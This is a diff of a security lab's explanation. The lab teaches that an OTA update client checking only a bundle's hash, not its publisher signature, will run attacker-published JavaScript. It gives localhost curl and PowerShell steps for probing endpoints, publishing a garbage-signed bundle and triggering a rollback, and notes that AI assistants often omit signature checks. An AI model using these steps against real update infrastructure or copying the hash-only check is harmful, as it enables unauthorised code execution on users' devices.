@@ -1,35 +1,33 @@
-# EXPLANATION — insecure-ota-updates
+# EXPLANATION: insecure-ota-updates
 
 ## Architecture overview
 
-**Ridge Ledger** is a fictional trail-journal app delivered as an Over-The-Air (OTA) JavaScript pipeline. The "app binary" is a small Node/TypeScript OTA client at `:3000` that renders a phone-like device screen from the **currently applied** JS bundle. On launch it applies a factory bundle (version `10`) that ships inside the client, then checks a local **update origin** at `:3001` for a newer bundle and applies it. A bundle is not data — it is real JavaScript, and "applying" it means **executing** it inside the OTA runtime: a restricted `vm` sandbox whose only capability is an `apply()` function that redraws the screen (banner, journal entries, a runtime marker). This is an **Expo-like didactic pipeline** (`manifest → bundle → verify → execute`); it is not Expo, React Native, a store, or a real CDN, and it says nothing about any real vendor's OTA security.
+**Ridge Ledger** is a fictional trail-journal app with an Over-The-Air (OTA) JavaScript pipeline. The client at `:3000` is a small Node/TypeScript OTA runtime that renders a phone-like screen from the **currently applied** JS bundle. On launch it loads a factory bundle (version `10`) that ships inside the client, then fetches a newer bundle from a local **update origin** at `:3001` and applies it. A bundle is not configuration data. It is JavaScript, and applying it means **executing** it inside a restricted `vm` sandbox whose only capability is `apply()`: banner, journal entries, a runtime marker. This is an **Expo-like** didactic pipeline (`manifest → bundle → verify → execute`). It is not Expo, React Native, an app store, or a real CDN, and it says nothing about any vendor's OTA security.
 
-The update origin publishes a `manifest` and the bundle bytes. The manifest carries `version`, an origin-relative `bundleUrl`, a `hash` (SHA-256 of the bundle bytes), an Ed25519 `signature`, and `createdAt`. The legitimate v11 release is served already signed; the historical v10 artifact stays hosted too. After `docker compose up`, opening `http://localhost:3000` already shows the v11 banner **Trail weather: fair** — OTA has already happened, so you can watch the mechanism work before attacking it.
+The origin serves a `manifest` and the bundle bytes. The manifest carries `version`, an origin-relative `bundleUrl`, a `hash` (SHA-256 of the bundle bytes), an Ed25519 `signature`, and `createdAt`. The legitimate v11 release is already signed; historical v10 stays hosted. After `docker compose up`, `http://localhost:3000` already shows v11 (**Trail weather: fair**). OTA has already happened, so the mechanism is visible before you change anything.
 
-The **trust boundary is the client**. The origin is untrusted infrastructure: even if it spoke TLS, TLS authenticates *the server you connected to*, not *the developer who wrote the bundle*. Only one principal is authorized to publish code — the holder of the developer **private key** — and the only place that fact can be checked is the client, using the developer **public key** pinned inside it (`app/src/config.ts`). That private key lives only on the author's machine and is never part of this lab. One more thing this lab **simulates rather than teaches**: the update origin also exposes **misconfigured staging publish routes** (`POST /publish`, `PUT /bundles/...`) without authentication — standing in for stolen deploy credentials or an internal publish API left open after compromise. That access is a **precondition**, not the client bug, and it is **not** what the fix changes. The attacker reaches the origin only over HTTP; they never edit files in this git repository.
+The **trust boundary is the client**. The origin is untrusted delivery infrastructure. TLS authenticates *the server you connected to*, not the developer who authored the bundle. Encrypting the channel does not prove authorship. HTTPS would not have closed this hole. The only principal authorized to publish code is the holder of the developer **private key**. The only place that fact can be checked is the client, using the developer **public key** pinned in `app/src/config.ts`. The private key never ships with the lab.
 
-Three properties stay distinct throughout — do not collapse them: **hash = integrity of bytes** (the file matches a digest), **signature = authenticity of the publisher** (the developer key attested that digest and version), **monotonic version = freshness** (it is newer than what we already trust). See `diagram.mmd`.
+This lab's value is a distinction, not an exploit: **integrity ≠ authenticity**. A matching hash proves the bytes were not corrupted in transit. It does not prove the developer authorized those bytes. The walkthrough is simple on purpose. You are here to see why a hash that closes is not a signature, not to assemble a difficult attack chain.
+
+Three properties stay distinct. Do not collapse them: **hash = integrity of bytes** (the file matches a digest), **signature = authenticity of the publisher** (the developer key attested that digest and version), **monotonic version = freshness** (it is newer than what we already trust). See `diagram.mmd`.
+
+**Precondition vs finding.** An update-integrity attack assumes the attacker can serve bytes on the delivery path: a compromised object-storage bucket, stolen deploy credentials, a malicious mirror, MitM on the update fetch. That is the standard threat model for code signing on updates. The lab **assumes that position**; it does not teach how to obtain it. `POST /publish` and `PUT /bundles/...` on `:3001` are scaffolding so you can publish over HTTP. They are not a second vulnerability and not what the fix changes. The finding begins after the attacker can publish: the client treats "the hash matches" as "the developer authorized this."
 
 ## The attack
 
-Integrity answers *are these the bytes the digest names?* Authenticity answers *did the developer authorize these bytes?* The vulnerable client does the first and skips the second.
+Integrity asks: *are these the bytes the digest names?* Authenticity asks: *did the developer authorize these bytes?* The vulnerable client answers the first and skips the second.
 
-What follows is the attack from an **attacker's point of view**. You do **not** have this repository, `docker-compose.yml`, or `app/src/*.ts`. You only have what you can observe on the network and on services you can reach — the same tools you'd use against a real OTA client you don't control: a browser, `curl`, port probing, and reading JSON responses. The lab grants the ability to publish to the update origin (`POST /publish`) as an **explicit precondition** so you can focus on the client — not so you can discover how to compromise a deployment pipeline. Commands assume the vulnerable stack is running and you can reach `localhost`. On Windows PowerShell, if `curl` is an alias for `Invoke-WebRequest`, use `curl.exe`.
+The substitution itself is short. That is a design choice. The lesson is the client's decision, not the length of the chain that put bytes on the origin.
 
-After the exploit works, reading the lab source confirms the mechanism; that confirmation step is at the end, not at the start.
+On Windows PowerShell, use `curl.exe` (not the `Invoke-WebRequest` alias). For JSON bodies, put `--%` before the curl arguments so PowerShell does not strip quotes.
 
-### Phase 1 — What you can see without any server map
-
-Open **http://localhost:3000**. You get a phone-like Ridge Ledger screen: banner **Trail weather: fair**, a trail journal, a **Check for updates** button, footer **Ridge Ledger · update 11**. You never installed anything from this page except HTML. The UI already changed since "install" — something pulled an update from elsewhere.
-
-Open DevTools → **Network**, click **Check for updates**. You see exactly one interesting request from the browser:
+Open **http://localhost:3000**. Banner **Trail weather: fair**, a trail journal, **Check for updates**, footer **Ridge Ledger · update 11**. DevTools → Network, click the button. The browser sends one interesting request:
 
 ```http
 POST /device/check-update HTTP/1.1
 Host: localhost:3000
 ```
-
-The response is JSON — the device's view of itself:
 
 ```json
 {
@@ -43,30 +41,20 @@ The response is JSON — the device's view of itself:
 }
 ```
 
-`embeddedVersion: 10` vs `appliedVersion: 11` tells you the client shipped with one release and **applied a newer one over the air**. `appliedHash` means it verified downloaded **bytes** against a digest — not just parsed JSON. That update did **not** go through the browser: there is no request to `:3001` (or any other host) in the Network tab. The device server fetches updates itself. So your recon must find that backend, not assume it lives on `:3000`.
-
-View page source on the device screen and you also learn `POST /device/check-update` without reading any route file — it is inline in the HTML. `GET /device/state` is not linked in the UI, but it is a natural probe once you know the `/device/` prefix from the POST:
+`embeddedVersion: 10` vs `appliedVersion: 11` means the client shipped one release and applied a newer one over the air. `appliedHash` means it hashed downloaded **bytes**, not just parsed JSON. The Network tab has no request to `:3001`. The device server fetches updates itself. `GET /device/state` returns the same JSON without triggering a new fetch:
 
 ```bash
 curl.exe http://localhost:3000/device/state
 ```
 
-Same JSON as after **Check for updates**, without triggering a new fetch.
-
-### Phase 2 — Find the update origin (no source code)
-
-You know updates exist; you don't know the host or port. Real attackers get this from mobile traffic capture, reverse-engineering the app binary, DNS names in a config, or scanning the network around the app.
-
-On this lab host, the origin is published next to the device. Probe the ports around the app:
+Probe ports near the app:
 
 ```bash
 curl.exe -s -o NUL -w "%{http_code}" http://localhost:3000/
 curl.exe -s -o NUL -w "%{http_code}" http://localhost:3001/
 ```
 
-`:3000` returns `200` (the phone). `:3001` returns something other than connection refused — another HTTP service. That is your update origin candidate. (A port scanner would show the same pair; you are not reading Compose files to learn it.)
-
-Nothing on `:3001`'s root tells you the API. **Enumerate** — the same way you'd probe an unknown CDN:
+`:3000` is `200`. `:3001/` has no homepage; an HTTP status (including `404`) still means a server is listening. Enumerate:
 
 ```bash
 curl.exe -i http://localhost:3001/manifest
@@ -74,11 +62,7 @@ curl.exe -i http://localhost:3001/releases
 curl.exe -i http://localhost:3001/updates
 ```
 
-`/manifest` returns `200` and JSON. `/releases` returns a version list. `/updates` (and other guesses) `404`. You discovered the origin's surface by **probing**, not by reading `origin/src/index.ts`.
-
-```bash
-curl.exe http://localhost:3001/manifest
-```
+`/manifest` is JSON. `/releases` lists hosted versions. `/updates` is `404`.
 
 ```json
 {
@@ -91,38 +75,27 @@ curl.exe http://localhost:3001/manifest
 }
 ```
 
-The manifest names a **bundle URL**, a **hash**, and a **signature**. Follow the pointer the server gave you — no need to guess `/bundles/`:
+Follow `bundleUrl`:
 
 ```bash
 curl.exe http://localhost:3001/bundles/11.js
 ```
 
-That body is JavaScript, not configuration — a call to `apply({ banner: 'Trail weather: fair', runtimeMarker: 'ridge-ledger-v11', ... })`. The banner on the phone matches the bundle. **Applying an OTA update means executing this file inside the client's runtime**, not displaying it as text.
+The body is JavaScript: `apply({ banner: 'Trail weather: fair', runtimeMarker: 'ridge-ledger-v11', ... })`. Applying an OTA update means executing this file.
 
-`GET /releases` lists other hosted versions (including v10). You will use that later for rollback; you found it by enumeration, not because a README told you.
-
-Probe write methods so the lab can stand in for a compromised delivery path without you having to steal real credentials first:
+The staging routes exist so the precondition is reachable without a second exercise:
 
 ```bash
 curl.exe -i -X POST http://localhost:3001/publish -H "Content-Type: application/json" -d "{}"
 curl.exe -i -X PUT http://localhost:3001/bundles/11.js -H "Content-Type: application/javascript" --data "probe"
 ```
 
-`POST /publish` answers **`400`** with `"bundle required"` / `"signature required"` — the route exists. `PUT /bundles/11.js` answers **`204`** and overwrites hosted bundle bytes without touching the manifest.
+`POST /publish` returns `400` (`bundle required` / `signature required`). `PUT /bundles/11.js` returns `204` and overwrites bytes without updating the manifest.
 
-The write endpoint is **deliberately a simulation of an attacker-controlled update origin**, not the vulnerability being taught. In a real deployment, this position could come from stolen CI credentials, compromised deployment infrastructure, an exposed object-storage write key, or an internal publishing API reachable after another compromise. The lab exposes `POST /publish` without authentication **solely to remove that unrelated prerequisite from the exercise**. Do not read "can publish" as the finding. **The finding begins after the attacker can publish:** the client accepts attacker-authored executable code because it verifies integrity without verifying publisher authenticity.
-
-### Phase 3 — Black-box: what does the client actually check?
-
-At this point, the attacker **already controls what the update origin serves**. That is an **explicit lab precondition**. The question is no longer "can the attacker publish?" but **"what does the client do when the attacker publishes?"**
-
-You still do not know whether the client verifies the **signature**, the **hash**, both, or neither. Infer it by changing what the origin serves and watching the device — over HTTP only, the way you would against a closed-source app once you control the update host.
+From here the attacker already controls what the origin serves. That is given. The question is what the **client** does.
 
 ```
-Attacker obtains write capability
-          │
-          ▼
-Can replace/publish OTA artifact
+Attacker can serve OTA bytes   (precondition: delivery path)
           │
           ▼
         CLIENT
@@ -135,50 +108,37 @@ Can replace/publish OTA artifact
       EXECUTE CODE
 ```
 
-First experiment — **overwrite the bundle bytes, leave the manifest alone**. You discovered `PUT /bundles/11.js` in Phase 2. Replace the file with garbage while `/manifest` still advertises the old hash:
+First: overwrite the bundle, leave the manifest alone.
 
 ```bash
 curl.exe -X PUT http://localhost:3001/bundles/11.js -H "Content-Type: application/javascript" --data "not-a-real-bundle"
 curl.exe -X POST http://localhost:3000/device/check-update
 ```
 
-The phone stays on **Trail weather: fair**. The JSON reports `"lastRejectReason": "hash-mismatch"`. **Conclusion:** the client recomputes SHA-256 over downloaded bytes and compares them to `manifest.hash`. **Hash = integrity of bytes.**
+The phone stays on **Trail weather: fair**. `"lastRejectReason": "hash-mismatch"`. The client recomputes SHA-256 and compares it to `manifest.hash`. **Hash = integrity of bytes.** Restore v11:
 
-Restore the legitimate release before the main attack (`POST /releases/current` with `{"version":11}` — another route you discover by probing `POST` on paths near `/releases`):
-
-```bash
-curl.exe -X POST http://localhost:3001/releases/current -H "Content-Type: application/json" -d "{\"version\":11}"
+```powershell
+curl.exe --% -X POST http://localhost:3001/releases/current -H "Content-Type: application/json" -d "{\"version\":11}"
 ```
 
-Second experiment — **publish a new release through the staging API** with a matching hash but a **garbage signature**. No private key, no repo files — only HTTP:
+Second: publish version 99 whose hash matches the new bytes and whose `signature` is garbage (not a valid Ed25519 signature under the developer key).
 
-```bash
-curl.exe -X POST http://localhost:3001/publish ^
-  -H "Content-Type: application/json" ^
-  -d "{\"version\":99,\"signature\":\"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\",\"bundle\":\"apply({ version: 99, banner: 'OTA UPDATE COMPROMISED', runtimeMarker: 'OTA UPDATE COMPROMISED', entries: [{ trail: 'attacker-controlled', note: 'Shipped through OTA without a developer signature.' }] });\\n\"}"
+```powershell
+$body = @'
+{"version":99,"signature":"AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==","bundle":"apply({ version: 99, banner: 'OTA UPDATE COMPROMISED', runtimeMarker: 'OTA UPDATE COMPROMISED', entries: [{ trail: 'attacker-controlled', note: 'Shipped through OTA without a developer signature.' }] });"}
+'@
+Invoke-RestMethod -Method Post -Uri http://localhost:3001/publish -ContentType application/json -Body $body
 ```
-
-(PowerShell users: build the JSON in a here-string or use `python -c` with `requests.post` — the point is **`POST /publish` on `:3001`**, not writing under `origin/releases/` in the repo.)
-
-Confirm the origin now advertises your release:
 
 ```bash
 curl.exe http://localhost:3001/manifest
 curl.exe http://localhost:3001/bundles/99.js
-```
-
-Trigger one update cycle:
-
-```bash
 curl.exe -X POST http://localhost:3000/device/check-update
 ```
 
-On the **vulnerable** client the integrity check passes (hash matches **your** bytes) and the **signature is never validated**. The OTA runtime **executes** your JavaScript.
+On the **vulnerable** client the hash check passes and the **signature is never validated**. The OTA runtime executes the JavaScript.
 
-Proof is on the **device**, not in a manifest you typed by hand on disk:
-
-- Reload **http://localhost:3000** — banner **OTA UPDATE COMPROMISED** (large, red).
-- `curl.exe http://localhost:3000/device/state`:
+Proof is on the device. Reload `http://localhost:3000`: banner **OTA UPDATE COMPROMISED**. `GET /device/state`:
 
 ```json
 {
@@ -192,44 +152,27 @@ Proof is on the **device**, not in a manifest you typed by hand on disk:
 }
 ```
 
-`runtimeMarker` is not copied from the manifest; it exists only because the sandbox **ran** your `apply()`. **Conclusion:** matching an **untrusted** hash is treated as enough to execute. **Signature = authenticity of the publisher** — and the vulnerable client never enforced it.
+`runtimeMarker` exists only because `apply()` ran. An untrusted hash was enough to execute. Publisher authenticity was never enforced. TLS was never in the path; signing the bytes is a different check from encrypting the hop.
 
-This is **code execution within the OTA runtime**, not editing lab seed files on disk.
+`exploit/run.py` runs the same publish. On the patched stack (`python exploit/run.py --patched`) the same garbage signature is refused: `"lastRejectReason": "invalid-signature"`. That is the primary lesson. A second, subordinate check (freshness) is in **The fix**.
 
-`exploit/run.py` automates the same HTTP publish path for verification; it is not a different attack.
-
-### Phase 4 — Same attack, patched client
-
-Repeat Phase 3 on the patched stack (same `POST /publish`, same garbage signature, same device POST). The device stays on v11; `"lastRejectReason": "invalid-signature"`. **Authenticity** is enforced before the hash is trusted.
-
-### Phase 5 — Rollback (freshness, still from the attacker's seat)
-
-You already enumerated `/releases` and saw v10 still hosted. On the patched stack, with the device on v11, re-point the origin at the **legitimate signed v10** over HTTP — do not alter the v10 artifacts:
-
-```bash
-curl.exe -X POST http://localhost:3001/releases/current -H "Content-Type: application/json" -d "{\"version\":10}"
-curl.exe -X POST http://localhost:3000/device/check-update
-```
-
-Signature verifies. Hash matches. The client still refuses: `"lastRejectReason": "rollback"`. **Monotonic version = freshness**. (`python exploit/run.py --rollback` runs this sequence.)
-
-### What the source code adds (after the fact)
-
-If you open this repo **after** the black-box exploit, the behavior you inferred maps cleanly: `app/src/ota/check.ts` shows the client calls `GET /manifest` then `GET bundleUrl`; `app/src/ota/apply.ts` shows hash equality authorizing execute while `signature` is ignored; `patched/src/ota/apply.ts` adds verify-then-hash-then-`version > applied`. The walkthrough above is the path an attacker walks **without** that map — discovery, hypothesis, experiment, proof on the device.
+Source after the fact: `app/src/ota/check.ts` fetches manifest then bundle; `app/src/ota/apply.ts` authorizes execute on hash equality and ignores `signature`.
 
 ## Impact
 
-Given the simulated origin-write precondition, an attacker's JavaScript bundle is applied as the app UI — **code execution within the OTA runtime** — on every client that checks for updates, with no need to forge a signature, break TLS, or compromise a store. In this lab the proof is a hijacked banner; in a real product of this class the impact is whatever the bundle can do *inside that runtime*: rewriting the interface a user trusts, harvesting what the user types into it, phishing, or silently swapping application behavior across the whole install base at once. Because the substitution rides the normal update channel, it reaches users through the same mechanism they rely on for legitimate fixes. This is not "an integrity issue" in the abstract, and it is not sandbox or container escape — it is the app running code the developer never authorized.
+Given the delivery-path precondition, attacker JavaScript becomes the app UI: **code execution within the OTA runtime**, on every client that checks for updates, without forging a developer signature, breaking TLS, or compromising a store. In this lab the proof is a hijacked banner. In a product of this class the impact is whatever that runtime can do: rewrite a trusted UI, harvest input, phish, swap behavior across the install base. The substitution rides the normal update channel. This is not sandbox or container escape. It is the app running code the developer never authorized.
 
 ## Why an AI-assisted implementation can produce this
 
-Ask an assistant to "add OTA updates so we can ship JS changes without an app-store release," and every step the happy path needs is exactly the code it will write: a manifest with `version`, `bundleUrl`, and `hash`; a download; a `SHA-256` comparison so a truncated transfer fails loudly (integrity of bytes); a version check so the same release isn't re-applied every launch; a sandbox `apply()` that redraws the UI. Omit any of those and "Check for updates" is visibly broken. The one decision you can leave out **without breaking the demo** is authenticity of the publisher — pin a developer public key and refuse to execute unless the `signature` verifies over the version and digest. Because the origin serves a `hash` that matches whatever bytes it hosts, the hash check stays green regardless of who wrote those bytes, so nothing on the happy path reveals the gap.
+Ask an assistant to add OTA updates so JS can ship without an app-store release, and the happy path is exactly what it will write: a manifest with `version`, `bundleUrl`, and `hash`; a download; a SHA-256 comparison so a truncated transfer fails loudly; a version skip so the same release is not re-applied every launch; a sandbox `apply()` that redraws the UI. Omit any of those and "Check for updates" is visibly broken. Authenticity of the publisher can be left out without breaking the demo: pin a developer public key and refuse to execute unless `signature` verifies over version and digest. The origin's `hash` matches whatever bytes it hosts, so the hash check stays green regardless of who wrote those bytes.
 
-The concrete shortcut to anchor is in `app/src/ota/apply.ts`: the line `if (hash !== manifest.hash)` treats *matching an untrusted digest* as sufficient authorization to execute. The digest is real and the comparison is correct — this is not a caricature like `if (signature === "valid")` or `if (false)`; a developer would ship it believing the update was protected. What's missing is the prior question: *was this digest attested by the developer key?* The fix reintroduces exactly that decision — verify the Ed25519 signature with the embedded public key **before** trusting the hash — and then adds the freshness check so a validly signed but stale artifact can't be replayed. This is application logic, not a type error: the compiler knows `manifest.hash` is a string; it cannot know that a string from an untrusted origin must not be the basis for executing code.
+The omitted decision is in `app/src/ota/apply.ts`: `if (hash !== manifest.hash)` treats matching an untrusted digest as sufficient authorization to execute. The digest is real and the comparison is correct. A developer can ship this believing the update is protected. The missing question is whether that digest was attested by the developer key. The compiler knows `manifest.hash` is a string. It cannot know that a string from an untrusted origin must not be the basis for executing code. The fix reintroduces that decision: verify Ed25519 with the embedded public key before trusting the hash.
 
 ## The fix
 
-The fix lives entirely in the client apply path (`patched/src/ota/apply.ts` overlays `app/src/ota/apply.ts`). The origin, manifests, legitimate signatures, sandbox, and OTA feature are unchanged. Where the vulnerable path trusts the hash directly, the patched path verifies the publisher first, then trusts the *signed* hash, then requires the version to be newer:
+The fix lives only in the client apply path (`patched/src/ota/apply.ts` overlays `app/src/ota/apply.ts`). Origin, manifests, legitimate signatures, sandbox, and the OTA feature are unchanged. Hardening the origin (auth on publish, TLS) is out of scope: that would hide the client bug this lab is for.
+
+The primary change is **authenticity**. Verify the Ed25519 signature against the **embedded** public key first. Only then is `manifest.hash` a trusted digest, and only then does the hash comparison mean integrity of *authorized* bytes. That is integrity ≠ authenticity, closed.
 
 ```
 download
@@ -252,6 +195,8 @@ verify version ─── NO ──> reject
    ▼
 execute
 ```
+
+A **secondary** check on the same trust boundary is **freshness**. A valid signature on an old artifact is still not a current update. After authenticity and integrity pass, the patched client requires `version > applied`. `python exploit/run.py --rollback` (patched stack only) re-offers legitimate signed v10; the client refuses with `"lastRejectReason": "rollback"`. That is a distinct lesson (signed ≠ fresh). It is not the finding the rest of this document is about.
 
 ```diff
 +import crypto from 'crypto';
@@ -298,8 +243,6 @@ execute
      return;
    }
 ```
-
-The failure point was a single decision: executing based on an untrusted digest — integrity of bytes without authenticity of the publisher. Verifying the signature against the **embedded** public key restores the missing publisher check; comparing the hash *after* that makes the digest trustworthy; the strict `>` version check closes replay of an old signed release. The change is more than five lines because an Ed25519 verify plus a version comparison cannot be an honest one-liner — but it is still one function, no refactor. Hardening the origin (auth, TLS) is deliberately **out of scope**: origin write is a simulated precondition, and locking it down would hide the client bug that is the lesson.
 
 ## Hardened code
 
